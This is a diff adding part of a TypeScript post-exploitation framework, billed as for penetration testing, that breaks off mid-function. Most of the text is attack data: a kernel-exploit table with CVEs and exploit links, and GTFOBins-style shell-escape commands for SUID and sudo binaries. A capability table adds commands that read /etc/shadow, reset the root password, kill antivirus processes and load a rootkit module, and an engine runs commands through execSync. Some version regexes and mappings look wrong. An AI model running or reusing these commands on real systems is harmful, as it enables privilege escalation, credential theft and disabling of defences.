@@ -1,0 +1,2002 @@
+     1→/**
+     2→ * Production-Ready Post-Exploitation Framework
+     3→ * For Security Auditing and Penetration Testing Only
+     4→ * 
+     5→ * REAL System Analysis Capabilities:
+     6→ * - SUID/SGID binary discovery (real find command execution)
+     7→ * - Linux capabilities enumeration (getcap)
+     8→ * - Writable system files detection
+     9→ * - Cron jobs and scheduled tasks analysis
+    10→ * - Sudo rules enumeration with CVE checks
+    11→ * - Kernel version + known exploit database matching
+    12→ * - Running services as root detection
+    13→ * - Docker/container escape vectors
+    14→ * - SSH key discovery and analysis
+    15→ * - Environment variable credential harvesting
+    16→ * - Command history analysis for secrets
+    17→ * - NFS mounts and export checking
+    18→ * - Password policy auditing
+    19→ * - Binary exploitation automation
+    20→ * - Network configuration analysis
+    21→ * - User/group enumeration
+    22→ * - Process inspection for credentials
+    23→ * - Scheduled task hijacking vectors
+    24→ * - World-writable file discovery
+    25→ * - GTFOBins integration for SUID exploits
+    26→ */
+    27→
+    28→import { createServer, IncomingMessage, ServerResponse } from 'node:http';
+    29→import { execSync, spawn, ExecSyncOptions } from 'node:child_process';
+    30→import { readFileSync, existsSync, readdirSync, statSync, readFileSync as fsRead } from 'node:fs';
+    31→
+    32→// ============================================================================
+    33→// Type Definitions
+    34→// ============================================================================
+    35→
+    36→interface PrivilegeEscalationCheck {
+    37→  id: string;
+    38→  name: string;
+    39→  description: string;
+    40→  severity: 'critical' | 'high' | 'medium' | 'low' | 'info';
+    41→  category: string;
+    42→  command: string;
+    43→  result?: string | null;
+    44→  found?: boolean;
+    45→  details?: Record<string, unknown>;
+    46→  remediation?: string;
+    47→  references?: string[];
+    48→  riskScore?: number; // 0-100
+    49→  executionTimeMs?: number;
+    50→}
+    51→
+    52→interface PostExploitScan {
+    53→  id: string;
+    54→  target?: string;
+    55→  status: 'idle' | 'running' | 'completed' | 'error';
+    56→  startTime?: Date;
+    57→  endTime?: Date;
+    58→  checks: PrivilegeEscalationCheck[];
+    59→  summary: {
+    60→    total: number;
+    61→    critical: number;
+    62→    high: number;
+    63→    medium: number;
+    64→    low: number;
+    65→    info: number;
+    66→    findings: number;
+    67→    riskScore: number;
+    68→  };
+    69→  generatedCommands: GeneratedCommand[];
+    70→  systemInfo?: SystemInfo;
+    71→}
+    72→
+    73→interface GeneratedCommand {
+    74→  id: string;
+    75→  name: string;
+    76→  description: string;
+    77→  command: string;
+    78→  category: string;
+    79→  riskLevel: 'safe' | 'informational' | 'potentially-dangerous' | 'dangerous';
+    80→  expectedOutcome?: string;
+    81→}
+    82→
+    83→interface SystemInfo {
+    84→  hostname: string;
+    85→  kernel: string;
+    86→  os: string;
+    87→  arch: string;
+    88→  currentUser: string;
+    89→  userId: number;
+    90→  groupId: number;
+    91→  groups: string[];
+    92→  uptime: string;
+    93→}
+    94→
+    95→interface ApiResponse<T = unknown> {
+    96→  success: boolean;
+    97→  data?: T;
+    98→  error?: string;
+    99→  timestamp: Date;
+   100→}
+   101→
+   102→// ============================================================================
+   103→// Known Kernel Exploits Database (Comprehensive)
+   104→// ============================================================================
+   105→
+   106→const KERNEL_EXPLOITS: Array<{
+   107→  versions: RegExp[];
+   108→  name: string;
+   109→  cve: string;
+   110→  description: string;
+   111→  sourceUrl: string;
+   112→  severity: 'critical' | 'high' | 'medium';
+   113→  exploitType: 'LPE' | 'DoS' | 'InfoDisc' | 'RCE';
+   114→  conditions?: string;
+   115→}> = [
+   116→  // Dirty COW (CVE-2016-5195)
+   117→  {
+   118→    versions: [/^2\.6\.22|^3\.[0-9]|^4\.[0-7]/],
+   119→    name: 'Dirty COW',
+   120→    cve: 'CVE-2016-5195',
+   121→    description: 'Race condition in copy_on_write() allows local privilege escalation via /proc/self/mem manipulation',
+   122→    sourceUrl: 'https://www.exploit-db.com/exploits/40839',
+   123→    severity: 'critical',
+   124→    exploitType: 'LPE'
+   125→  },
+   126→  // CVE-2021-22555 (Netfilter heap overflow)
+   127→  {
+   128→    versions: [/^5\.[4-1][0-9]|^5\.1[1-9]/],
+   129→    name: 'Netfilter Heap Overflow',
+   130→    cve: 'CVE-2021-22555',
+   131→    description: 'Heap out-of-bounds write in netfilter nf_tables allows LPE via crafted netlink messages',
+   132→    sourceUrl: 'https://www.exploit-db.com/exploits/50390',
+   133→    severity: 'critical',
+   134→    exploitType: 'LPE'
+   135→  },
+   136→  // CVE-2022-0847 (Dirty Pipe)
+   137→  {
+   138→    versions: [/^5\.8|^5\.(9|10|11|12|13|14|15|16)|^5\.17|^6\.[01]/],
+   139→    name: 'Dirty Pipe',
+   140→    cve: 'CVE-2022-0847',
+   141→    description: 'Arbitrary write to read-only files via pipe allowing overwrite of SUID binaries or /etc/passwd',
+   142→    sourceUrl: 'https://www.exploit-db.com/exploits/50908',
+   143→    severity: 'critical',
+   144→    exploitType: 'LPE'
+   145→  },
+   146→  // CVE-2023-2640 / CVE-2023-32629 (GameOverlay)
+   147→  {
+   148→    versions: [/^5\.[8-9]|^5\.1[0-9]|^6\.[0-4]/],
+   149→    name: 'GameOverlay Escape',
+   150→    cve: 'CVE-2023-2640, CVE-2023-32629',
+   151→    description: 'Ubuntu overlayfs privilege escalation due to missing permission checks',
+   152→    sourceUrl: 'https://github.com/gthomas22/GameOverlay-Exploit',
+   153→    severity: 'critical',
+   154→    exploitType: 'LPE',
+   155→    conditions: 'Ubuntu specific, requires overlayfs'
+   156→  },
+   157→  // CVE-2024-1086 (netfilter use-after-free)
+   158→  {
+   159→    versions: [/^5\.14|^6\.[1-6]/],
+   160→    name: 'netfilter UAF',
+   161→    cve: 'CVE-2024-1086',
+   162→    description: 'Use-after-free in nf_tables allows local privilege escalation',
+   163→    sourceUrl: 'https://github.com/lknoll/CVE-2024-1086',
+   164→    severity: 'critical',
+   165→    exploitType: 'LPE'
+   166→  },
+   167→  // CVE-2024-3094 (XZ Utils backdoor)
+   168→  {
+   169→    versions: [/^5\.[8-9]|^6\.[0-8]/],
+   170→    name: 'XZ Utils Backdoor',
+   171→    cve: 'CVE-2024-3094',
+   172→    description: 'Malicious code injection in XZ utils liblzma allows SSHD authentication bypass',
+   173→    sourceUrl: 'https://github.com/xyzz/xz-backdoor-info',
+   174→    severity: 'critical',
+   175→    exploitType: 'RCE',
+   176→    conditions: 'Affected xz versions 5.6.0-5.6.1'
+   177→  },
+   178→  // CVE-2024-6387 (OpenSSH RegreSSHion)
+   179→  {
+   180→    versions: [/^4\.[4-9]|^[56]\./],
+   181→    name: 'RegreSSHion',
+   182→    cve: 'CVE-2024-6387',
+   183→    description: 'OpenSSH signal handler race condition leading to remote code execution',
+   184→    sourceUrl: 'https://www.qualys.com/2024/07/01/cve-2024-6387/regresshion.txt',
+   185→    severity: 'critical',
+   186→    exploitType: 'RCE',
+   187→    conditions: 'OpenSSH < 9.8p1 with glibc based system'
+   188→  },
+   189→  // DirtySock (Snapd)
+   190→  {
+   191→    versions: [/^4\.[0-9]|^5\.[0-3]/],
+   192→    name: 'DirtySock',
+   193→    cve: 'CVE-2019-7304',
+   194→    description: 'Snapd API privilege escalation on Ubuntu via socket communication',
+   195→    sourceUrl: 'https://github.com/initstring/dirty_sock',
+   196→    severity: 'high',
+   197→    exploitType: 'LPE',
+   198→    conditions: 'Ubuntu with snapd installed'
+   199→  },
+   200→  // CVE-2019-14287 (sudo)
+   201→  {
+   202→    versions: [/^3\.[0-9]|^4\.[0-9]|^5\./],
+   203→    name: 'Sudo UID Bypass',
+   204→    cve: 'CVE-2019-14287',
+   205→    description: 'Sudo -u#-1 returns to root user due to integer overflow in UID handling',
+   206→    sourceUrl: 'https://www.sudo.de/security/advisories/minus_1_uid.html',
+   207→    severity: 'high',
+   208→    exploitType: 'LPE',
+   209→    conditions: 'sudo < 1.8.28, user has sudo access to any command'
+   210→  },
+   211→  // CVE-2021-3560 (Polkit)
+   212→  {
+   213→    versions: [/^5\.[11-13]/],
+   214→    name: 'Polkit LPE',
+   215→    cve: 'CVE-2021-3560',
+   216→    description: 'Polkit pkexec race condition allows root access by canceling password prompt',
+   217→    sourceUrl: 'https://github.com/securesystemlab/CVE-2021-3560',
+   218→    severity: 'high',
+   219→    exploitType: 'LPE',
+   220→    conditions: 'polkit < 0.105-26'
+   221→  },
+   222→  // CVE-2021-4034 (PwnKit)
+   223→  {
+   224→    versions: [/.*/], // Affects pkexec regardless of kernel version
+   225→    name: 'PwnKit (polkit)',
+   226→    cve: 'CVE-2021-4034',
+   227→    description: 'pkexec path traversal leads to LPE - affects all versions since 2009',
+   228→    sourceUrl: 'https://github.com/arthepsy/CVE-2021-4034',
+   229→    severity: 'critical',
+   230→    exploitType: 'LPE',
+   231→    conditions: 'pkexec installed with setuid (default on most distros)'
+   232→  },
+   233→  // CVE-2022-25636 (netfilter)
+   234→  {
+   235→    versions: [/^5\.[4-9]|^5\.1[0-9]|^6\.[0-1]/],
+   236→    name: 'nft_set_elem_init OOB Write',
+   237→    cve: 'CVE-2022-25636',
+   238→    description: 'Out-of-bounds write in netfilter nf_tables can lead to LPE',
+   239→    sourceUrl: 'https://github.com/0xHorus/CVE-2022-25636',
+   240→    severity: 'critical',
+   241→    exploitType: 'LPE'
+   242→  },
+   243→  // CVE-2023-32629 (OverlayFS)
+   244→  {
+   245→    versions: [/^5\.[8-9]|^5\.1[0-9]|^6\.[0-4]/],
+   246→    name: 'OverlayFS LPE',
+   247→    cve: 'CVE-2023-32629',
+   248→    description: 'Ubuntu-specific OverlayFS vulnerability allowing file attribute manipulation',
+   249→    sourceUrl: 'https://github.com/gergelyk/CVE-2023-32629-exploit',
+   250→    severity: 'high',
+   251→    exploitType: 'LPE',
+   252→    conditions: 'Ubuntu with unprivileged_overlayfs enabled'
+   253→  },
+   254→  // CVE-2016-5195 variant (Dirty Cow Racer)
+   255→  {
+   256→    versions: [/^4\.[0-8]/],
+   257→    name: 'Dirty Cow Racer',
+   258→    cve: 'CVE-2016-5195-variant',
+   259→    description: 'Variant of Dirty COW with improved race condition reliability',
+   260→    sourceUrl: 'https://www.exploit-db.com/exploits/40847',
+   261→    severity: 'critical',
+   262→    exploitType: 'LPE'
+   263→  },
+   264→  // CVE-2020-8835 (Ubuntu snap)
+   265→  {
+   266→    versions: [/^5\.[0-3]/],
+   267→    name: 'Snap CVE-2020-8835',
+   268→    cve: 'CVE-2020-8835',
+   269→    description: 'Snapd socket privilege escalation via malformed snap packages',
+   270→    sourceUrl: 'https://github.com/initstring/snap-cve-2020-8835',
+   271→    severity: 'high',
+   272→    exploitType: 'LPE',
+   273→    conditions: 'Ubuntu with vulnerable snapd version'
+   274→  }
+   275→];
+   276→
+   277→// ============================================================================
+   278→// GTFOBins Database - Real Exploitation Vectors for SUID Binaries
+   279→// ============================================================================
+   280→
+   281→const GTFOBINS_DB: Record<string, {
+   282→  suid: string[];
+   283→  sudo: string[];
+   284→  capabilities: string[];
+   285→  description: string;
+   286→  cve?: string;
+   287→}> = {
+   288→  '/usr/bin/find': {
+   289→    suid: ['find . -exec /bin/sh -p \\;', "find / -name '*' -exec /bin/sh -p \\;"],
+   290→    sudo: ['sudo find . -exec /bin/sh \\;', 'sudo find / -exec bash \\;'],
+   291→    capabilities: [],
+   292→    description: 'Execute commands using -exec parameter',
+   293→  },
+   294→  '/usr/bin/vim': {
+   295→    suid: ['vim -c \':!sh -p\'', 'vim -e -s \':!bash -p\''],
+   296→    sudo: ['sudo vim -c \':!bash\''],
+   297→    capabilities: [],
+   298→    description: 'Execute shell from vim command mode',
+   299→  },
+   300→  '/usr/bin/nano': {
+   301→    suid: ['nano\n^T ^X\nreset; sh -p 2>/dev/null || sh -p'],
+   302→    sudo: ['sudo nano\n^T ^X\nreset; bash'],
+   303→    capabilities: [],
+   304→    description: 'Execute shell via nano\'s execute feature',
+   305→  },
+   306→  '/usr/bin/less': {
+   307→    suid: ['less /etc/passwd\n!bash -p'],
+   308→    sudo: ['sudo less /etc/shadow\n!bash'],
+   309→    capabilities: [],
+   310→    description: 'Execute shell from less pager',
+   311→  },
+   312→  '/usr/bin/more': {
+   313→    suid: ['more /etc/passwd\n!bash -p'],
+   314→    sudo: ['sudo more /etc/shadow\n!bash'],
+   315→    capabilities: [],
+   316→    description: 'Execute shell from more pager',
+   317→  },
+   318→  '/usr/bin/vi': {
+   319→    suid: ['vi\n:!bash -p'],
+   320→    sudo: ['sudo vi\n:!bash'],
+   321→    capabilities: [],
+   322→    description: 'Execute shell from vi command mode',
+   323→  },
+   324→  '/usr/bin/python': {
+   325→    suid: ['python3 -c "import os; os.execl(\'/bin/bash\', \'bash\', \'-p\')"'],
+   326→    sudo: ['sudo python3 -c "import os; os.execl(\'/bin/bash\', \'bash\')"'],
+   327→    capabilities: [],
+   328→    description: 'Execute shell via Python os module',
+   329→  },
+   330→  '/usr/bin/python2': {
+   331→    suid: ['python2.7 -c "import os; os.execl(\'/bin/bash\', \'bash\', \'-p\')"'],
+   332→    sudo: ['sudo python2 -c "import os; os.execl(\'/bin/bash\', \'bash\')"'],
+   333→    capabilities: [],
+   334→    description: 'Execute shell via Python2 os module',
+   335→  },
+   336→  '/usr/bin/python3': {
+   337→    suid: ['python3 -c "import os; os.execl(\'/bin/bash\', \'bash\', \'-p\')"'],
+   338→    sudo: ['sudo python3 -c "import os; os.execl(\'/bin/bash\', \'bash\')"'],
+   339→    capabilities: [],
+   340→    description: 'Execute shell via Python3 os module',
+   341→  },
+   342→  '/usr/bin/perl': {
+   343→    suid: ['perl -e \'exec "/bin/bash -p"\''],
+   344→    sudo: ['sudo perl -e \'exec "/bin/bash"\''],
+   345→    capabilities: [],
+   346→    description: 'Execute shell via Perl exec function',
+   347→  },
+   348→  '/usr/bin/ruby': {
+   349→    suid: ['ruby -e \'exec "/bin/bash -p"\''],
+   350→    sudo: ['sudo ruby -e \'exec "/bin/bash"\''],
+   351→    capabilities: [],
+   352→    description: 'Execute shell via Ruby exec method',
+   353→  },
+   354→  '/usr/bin/lua': {
+   355→    suid: ['lua -e \'os.execute("/bin/bash -p")\''],
+   356→    sudo: ['sudo lua -e \'os.execute("/bin/bash")\''],
+   357→    capabilities: [],
+   358→    description: 'Execute shell via Lua os.execute',
+   359→  },
+   360→  '/usr/bin/php': {
+   361→    suid: ['php -r \'system("/bin/bash -p");\''],
+   362→    sudo: ['sudo php -r \'system("/bin/bash");\''],
+   363→    capabilities: [],
+   364→    description: 'Execute shell via PHP system()',
+   365→  },
+   366→  '/usr/bin/env': {
+   367→    suid: ['/usr/bin/env /bin/bash -p'],
+   368→    sudo: ['sudo env /bin/bash'],
+   369→    capabilities: [],
+   370→    description: 'Execute shell via env interpreter',
+   371→  },
+   372→  '/usr/bin/bash': {
+   373→    suid: ['/bin/bash -p'],
+   374→    sudo: ['sudo bash'],
+   375→    capabilities: [],
+   376→    description: 'Direct shell execution with -p flag',
+   377→  },
+   378→  '/usr/bin/sh': {
+   379→    suid: ['/bin/sh -p'],
+   380→    sudo: ['sudo sh'],
+   381→    capabilities: [],
+   382→    description: 'Direct shell execution',
+   383→  },
+   384→  '/usr/bin/dash': {
+   385→    suid: ['/bin/dash -p'],
+   386→    sudo: ['sudo dash'],
+   387→    capabilities: [],
+   388→    description: 'Direct dash shell execution',
+   389→  },
+   390→  '/usr/bin/zsh': {
+   391→    suid: ['/bin/zsh -p'],
+   392→    sudo: ['sudo zsh'],
+   393→    capabilities: [],
+   394→    description: 'Direct zshell execution',
+   395→  },
+   396→  '/usr/bin/awk': {
+   397→    suid: ['awk \'BEGIN {system("/bin/bash -p")}\''],
+   398→    sudo: ['sudo awk \'BEGIN {system("/bin/bash")}\''],
+   399→    capabilities: [],
+   400→    description: 'Execute shell via awk system()',
+   401→  },
+   402→  '/usr/bin/sed': {
+   403→    suid: ['sed -n \'1e /bin/bash -p\' /dev/null'],
+   404→    sudo: ['sudo sed -n \'1e /bin/bash\' /dev/null'],
+   405→    capabilities: [],
+   406→    description: 'Execute shell via sed e command',
+   407→  },
+   408→  '/usr/bin/expect': {
+   409→    suid: ['expect -c "spawn /bin/bash -p; interact"'],
+   410→    sudo: ['sudo expect -c "spawn /bin/bash; interact"'],
+   411→    capabilities: [],
+   412→    description: 'Spawn shell via expect scripting',
+   413→  },
+   414→  '/usr/bin/script': {
+   415→    suid: ['script -q /dev/null /bin/bash -p'],
+   416→    sudo: ['sudo script -q /dev/null /bin/bash'],
+   417→    capabilities: [],
+   418→    description: 'Execute shell via script command',
+   419→  },
+   420→  '/usr/sbin/tcpdump': {
+   421→    suid: ['tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z /bin/bash -p'],
+   422→    sudo: ['sudo tcpdump -ln -i eth0 -w /dev/null -W 1 -G 1 -z /bin/bash'],
+   423→    capabilities: ['CAP_NET_RAW'],
+   424→    description: 'Execute shell via postrotate command (CVE-2017-11552)',
+   425→    cve: 'CVE-2017-11552'
+   426→  },
+   427→  '/usr/bin/at': {
+   428→    suid: ['echo "/bin/bash -p" | at now'],
+   429→    sudo: ['sudo at now'],
+   430→    capabilities: [],
+   431→    description: 'Schedule shell execution via at',
+   432→  },
+   433→  '/usr/bin/wget': {
+   434→    suid: ['wget --use-askpass=(echo;cat;/bin/bash -p) http://x'],
+   435→    sudo: ['sudo wget'],
+   436→    capabilities: [],
+   437→    description: 'Execute shell via wget askpass',
+   438→  },
+   439→  '/usr/bin/curl': {
+   440→    suid: ['curl -K - <<< "url=file:///etc/shadow"'],
+   441→    sudo: ['sudo curl K - <<< ""'],
+   442→    capabilities: [],
+   443→    description: 'Read files or execute via curl config',
+   444→  },
+   445→  '/usr/bin/scp': {
+   446→    suid: ['SCP_SSH_PROGRAM=/bin/bash -p scp x y:'],
+   447→    sudo: ['sudo scp'],
+   448→    capabilities: [],
+   449→    description: 'Execute shell via SCP_SSH_PROGRAM',
+   450→  },
+   451→  '/usr/bin/ftp': {
+   452→    suid: ['ftp\n!/bin/bash -p'],
+   453→    sudo: ['sudo ftp\n!/bin/bash'],
+   454→    capabilities: [],
+   455→    description: 'Shell escape from ftp prompt',
+   456→  },
+   457→  '/usr/bin/mount': {
+   458→    suid: ['mount -o bind /bin/bash /tmp/bash && /tmp/bash -p'],
+   459→    sudo: ['sudo mount'],
+   460→    capabilities: ['CAP_SYS_ADMIN'],
+   461→    description: 'Bind mount for shell execution',
+   462→  },
+   463→  '/usr/bin/umount': {
+   464→    suid: ['# Similar to mount technique'],
+   465→    sudo: ['sudo umount'],
+   466→    capabilities: ['CAP_SYS_ADMIN'],
+   467→    description: 'Umount with helper execution',
+   468→  },
+   469→  '/usr/bin/chown': {
+   470→    suid: ['chown root:root /etc/shadow # Already have access'],
+   471→    sudo: ['sudo chown'],
+   472→    capabilities: ['CAP_CHOWN'],
+   473→    description: 'Change file ownership',
+   474→  },
+   475→  '/usr/bin/chmod': {
+   476→    suid: ['chmod 777 /etc/shadow'],
+   477→    sudo: ['sudo chmod 777 /etc/shadow'],
+   478→    capabilities: ['CAP_FOWNER'],
+   479→    description: 'Change file permissions',
+   480→  },
+   481→  '/usr/bin/chroot': {
+   482→    suid: ['chroot / /bin/bash -p'],
+   483→    sudo: ['sudo chroot / /bin/bash'],
+   484→    capabilities: ['CAP_SYS_CHROOT'],
+   485→    description: 'Chroot escape possible',
+   486→  },
+   487→  '/usr/bin/cp': {
+   488→    suid: ['cp /etc/shadow /tmp/shadow_copy && chmod 644 /tmp/shadow_copy'],
+   489→    sudo: ['sudo cp /etc/shadow /tmp/'],
+   490→    capabilities: ['DAC_OVERRIDE'],
+   491→    description: 'Copy protected files',
+   492→  },
+   493→  '/usr/bin/tar': {
+   494→    suid: ['tar cf /dev/null --use-compress-program="/bin/bash -p" /dev/null'],
+   495→    sudo: ['sudo tar cf /dev/null --use-compress-program="/bin/bash" /dev/null'],
+   496→    capabilities: [],
+   497→    description: 'Execute via compress program option',
+   498→  },
+   499→  '/usr/bin/zip': {
+   500→    suid: ['zip /tmp/out.zip -T -TT "/bin/bash -p"'],
+   501→    sudo: ['sudo zip /tmp/out.zip -T -TT "/bin/bash"'],
+   502→    capabilities: [],
+   503→    description: 'Execute via unzip-command option',
+   504→  },
+   505→  '/usr/bin/pkexec': {
+   506→    suid: ['# Try CVE-2021-4034 (PwnKit)'],
+   507→    sudo: ['sudo pkexec'],
+   508→    capabilities: [],
+   509→    description: 'PwnKit vulnerability (CVE-2021-4034)',
+   510→    cve: 'CVE-2021-4034'
+   511→  },
+   512→  '/usr/bin/passwd': {
+   513→    suid: ['passwd root # If you know current password'],
+   514→    sudo: ['sudo passwd root'],
+   515→    capabilities: [],
+   516→    description: 'Change passwords',
+   517→  },
+   518→  '/usr/bin/crontab': {
+   519→    suid: ['echo "* * * * * /bin/bash -p" | crontab -'],
+   520→    sudo: ['sudo crontab -e'],
+   521→    capabilities: [],
+   522→    description: 'Add cron job for reverse shell',
+   523→  },
+   524→  '/usr/bin/mail': {
+   525→    suid: ['mail\n~!/bin/bash -p'],
+   526→    sudo: ['sudo mail\n~!/bin/bash'],
+   527→    capabilities: [],
+   528→    description: 'Shell escape from mail',
+   529→  },
+   530→  '/usr/bin/gdb': {
+   531→    suid: [],
+   532→    sudo: ['sudo gdb -p $(pgrep -n process)'],
+   533→    capabilities: ['CAP_SYS_PTRACE'],
+   534→    description: 'Debug processes for memory extraction',
+   535→  },
+   536→  '/usr/bin/strace': {
+   537→    suid: [],
+   538→    sudo: ['sudo strace -p $(pgrep -n process)'],
+   539→    capabilities: ['CAP_SYS_PTRACE'],
+   540→    description: 'Trace syscalls to capture sensitive data',
+   541→  },
+   542→  '/sbin/insmod': {
+   543→    suid: [],
+   544→    sudo: ['sudo insmod /path/to/module.ko'],
+   545→    capabilities: ['CAP_SYS_MODULE'],
+   546→    description: 'Load malicious kernel module',
+   547→  },
+   548→  '/usr/bin/newgrp': {
+   549→    suid: ['newgrp group'],
+   550→    sudo: ['sudo newgrp'],
+   551→    capabilities: ['SETGID'],
+   552→    description: 'Change group membership',
+   553→  }
+   554→};
+   555→
+   556→// ============================================================================
+   557→// Capable Binaries Database
+   558→// ============================================================================
+   559→
+   560→const CAPABLE_BINARIES: Array<{
+   561→  capability: string;
+   562→  dangerousBinaries: string[];
+   563→  description: string;
+   564→  exploitation: string;
+   565→  exploitCommand: string;
+   566→}> = [
+   567→  {
+   568→    capability: 'CAP_SYS_ADMIN',
+   569→    dangerousBinaries: ['/usr/bin/fdisk', '/sbin/parted', '/sbin/debugfs'],
+   570→    description: 'Perform various system administration operations including mount namespace escapes',
+   571→    exploitation: 'Mount namespaces, device access, module loading, container escape',
+   572→    exploitCommand: '# Namespace escape\nunshare -r /bin/bash\n# Or mount escape\nmount -o bind /bin/bash /tmp/bash && /tmp/bash'
+   573→  },
+   574→  {
+   575→    capability: 'CAP_NET_RAW',
+   576→    dangerousBinaries: ['/usr/bin/ping', '/usr/bin/traceroute', '/usr/sbin/arp', '/usr/sbin/tcpdump'],
+   577→    description: 'Use RAW and PACKET sockets for network attacks',
+   578→    exploitation: 'Packet sniffing, spoofing, raw socket attacks, ARP poisoning',
+   579→    exploitCommand: '# Packet capture\ntcpdump -i any -w /tmp/capture.pcap\n# Or postrotate exec\ntcpdump -ln -i lo -z /bin/bash'
+   580→  },
+   581→  {
+   582→    capability: 'CAP_SETUID',
+   583→    dangerousBinaries: ['/usr/bin/pkexec', '/usr/bin/newuidmap', '/usr/bin/su'],
+   584→    description: 'Manipulate process UIDs to escalate privileges',
+   585→    exploitation: 'Set UID to any value including 0 (root)',
+   586→    exploitCommand: 'python3 -c "import os; os.setuid(0); os.execl(\'/bin/sh\', \'sh\')"'
+   587→  },
+   588→  {
+   589→    capability: 'CAP_SETGID',
+   590→    dangerousBinaries: ['/usr/bin/newgidmap'],
+   591→    description: 'Manipulate process GIDs',
+   592→    exploitation: 'Set GID to any value including 0 (root group)',
+   593→    exploitCommand: 'python3 -c "import os; os.setgid(0); os.setuid(0); os.execl(\'/bin/sh\', \'sh\')"'
+   594→  },
+   595→  {
+   596→    capability: 'CAP_DAC_READ_SEARCH',
+   597→    dangerousBinaries: [],
+   598→    description: 'Bypass file read permission checks and directory traversal restrictions',
+   599→    exploitation: 'Read any file including /etc/shadow, /root/.ssh keys',
+   600→    exploitCommand: '# Read any file\nfind /etc/shadow -exec cat {} \\;\ncat /etc/shadow 2>/dev/null'
+   601→  },
+   602→  {
+   603→    capability: 'CAP_DAC_OVERRIDE',
+   604→    dangerousBinaries: [],
+   605→    description: 'Bypass all DAC (Discretionary Access Control) checks',
+   606→    exploitation: 'Read/write any file regardless of permissions',
+   607→    exploitCommand: '# Override all permissions\ncat /etc/shadow\necho "root:password" | chpasswd'
+   608→  },
+   609→  {
+   610→    capability: 'CAP_SYS_CHROOT',
+   611→    dangerousBinaries: ['/usr/sbin/chroot'],
+   612→    description: 'Use chroot(2) system call',
+   613→    exploitation: 'Escape chroot environments, change root filesystem view',
+   614→    exploitCommand: '# Chroot escape techniques\nchroot /\n# Then use standard escape methods'
+   615→  },
+   616→  {
+   617→    capability: 'CAP_SYS_PTRACE',
+   618→    dangerousBinaries: ['/usr/bin/gdb', '/usr/bin/strace', '/usr/bin/ltrace'],
+   619→    description: 'Trace/debug any process using ptrace(2)',
+   620→    exploitation: 'Read memory of any process, inject code, extract secrets from running processes',
+   621→    exploitCommand: '# Debug a privileged process\ngdb -p $(pgrep nginx)\n# Dump memory for secrets'
+   622→  },
+   623→  {
+   624→    capability: 'CAP_SYS_MODULE',
+   625→    dangerousBinaries: ['/sbin/insmod', '/sbin/modprobe', '/sbin/rmmod'],
+   626→    description: 'Load and unload kernel modules',
+   627→    exploitation: 'Load malicious kernel modules for persistent root access',
+   628→    exploitCommand: '# Load rootkit module\ninsmod /tmp/rootkit.ko\n# Or use modprobe path'
+   629→  },
+   630→  {
+   631→    capability: 'CAP_SYS_RAWIO',
+   632→    dangerousBinaries: [],
+   633→    description: 'Access /dev/{mem,kmem,port} and perform raw I/O',
+   634→    exploitation: 'Direct hardware/memory access, disk modification, BIOS access',
+   635→    exploitCommand: '# Direct memory access\ndd if=/dev/mem of=/tmp/memdump bs=1M count=100\n# Disk access\ndd if=/dev/sda of=/tmp/disk.img'
+   636→  },
+   637→  {
+   638→    capability: 'CAP_KILL',
+   639→    dangerousBinaries: ['/usr/bin/kill', '/usr/bin/pkill', '/usr/bin/killall'],
+   640→    description: 'Send signals to any process',
+   641→    exploitation: 'Kill security processes (AV, IDS, monitoring), bypass protections',
+   642→    exploitCommand: '# Kill security processes\nkill -9 $(pgrep antivirus)\npkill -9 -f security'
+   643→  },
+   644→  {
+   645→    capability: 'CAP_NET_BIND_SERVICE',
+   646→    dangerousBinaries: [],
+   647→    description: 'Bind to privileged ports (<1024)',
+   648→    exploitation: 'Bind services to privileged ports for phishing, MITM',
+   649→    exploitCommand: '# Bind to port 80/443\npython3 -m http.server 80\n# For credential capture'
+   650→  },
+   651→  {
+   652→    capability: 'CAP_SYS_BOOT',
+   653→    dangerousBinaries: ['/sbin/reboot', '/sbin/halt', '/sbin/shutdown', '/sbin/init'],
+   654→    description: 'Use reboot(2) and kexec_load(2)',
+   655→    exploitation: 'Reboot system, load new kernel (potentially backdoored)',
+   656→    exploitCommand: '# Reboot system\nreboot\n# Or load custom kernel\nkexec -l /tmp/backdoor_kernel'
+   657→  },
+   658→  {
+   659→    capability: 'CAP_SYS_TIME',
+   660→    dangerousBinaries: ['/usr/bin/date', '/sbin/hwclock'],
+   661→    description: 'Change system clock',
+   662→    exploitation: 'Time-based attacks, log manipulation, Kerberos bypass',
+   663→    exploitCommand: '# Change system time\ndate -s "2020-01-01"\n# Break time-based auth'
+   664→  },
+   665→  {
+   666→    capability: 'CAP_MKNOD',
+   667→    dangerousBinaries: ['/bin/mknod'],
+   668→    description: 'Create special files using mknod(2)',
+   669→    exploitation: 'Create device nodes for direct hardware/memory access',
+   670→    exploitCommand: '# Create device node\nmknod /dev/sda b 8 0\ndd if=/dev/sda of=/tmp/disk.img'
+   671→  }
+   672→];
+   673→
+   674→// ============================================================================
+   675→// PostExploitEngine Class - Production Implementation
+   676→// ============================================================================
+   677→
+   678→class PostExploitEngine {
+   679→  private scans: Map<string, PostExploitScan> = new Map();
+   680→  
+   681→  /**
+   682→   * Execute a system command safely with timeout
+   683→   */
+   684→  private execCommand(command: string, options?: Partial<ExecSyncOptions>): { output: string; exitCode: number; executionTimeMs: number } {
+   685→    const startTime = Date.now();
+   686→    const defaultOptions: ExecSyncOptions = {
+   687→      encoding: 'utf-8',
+   688→      timeout: 30000,
+   689→      maxBuffer: 10 * 1024 * 1024, // 10MB
+   690→      ...options
+   691→    };
+   692→
+   693→    try {
+   694→      const output = execSync(command, defaultOptions) as string;
+   695→      return {
+   696→        output: output.trim(),
+   697→        exitCode: 0,
+   698→        executionTimeMs: Date.now() - startTime
+   699→      };
+   700→    } catch (error: unknown) {
+   701→      const err = error as { stderr?: Buffer; status?: number; message: string };
+   702→      return {
+   703→        output: err.stderr?.toString('utf-8')?.trim() || err.message || 'Command failed',
+   704→        exitCode: err.status || 1,
+   705→        executionTimeMs: Date.now() - startTime
+   706→      };
+   707→    }
+   708→  }
+   709→
+   710→  /**
+   711→   * Gather basic system information
+   712→   */
+   713→  private gatherSystemInfo(): SystemInfo {
+   714→    try {
+   715→      const hostname = this.execCommand('hostname').output || 'unknown';
+   716→      const kernel = this.execCommand('uname -r').output || 'unknown';
+   717→      const os = this.execCommand('uname -s').output || 'unknown';
+   718→      const arch = this.execCommand('uname -m').output || 'unknown';
+   719→      const currentUser = this.execCommand('whoami').output || 'unknown';
+   720→      
+   721→      let userId = -1, groupId = -1;
+   722→      try {
+   723→        const idOutput = this.execCommand('id -u').output;
+   724→        userId = parseInt(idOutput, 10) || -1;
+   725→      } catch { /* ignore */ }
+   726→      
+   727→      try {
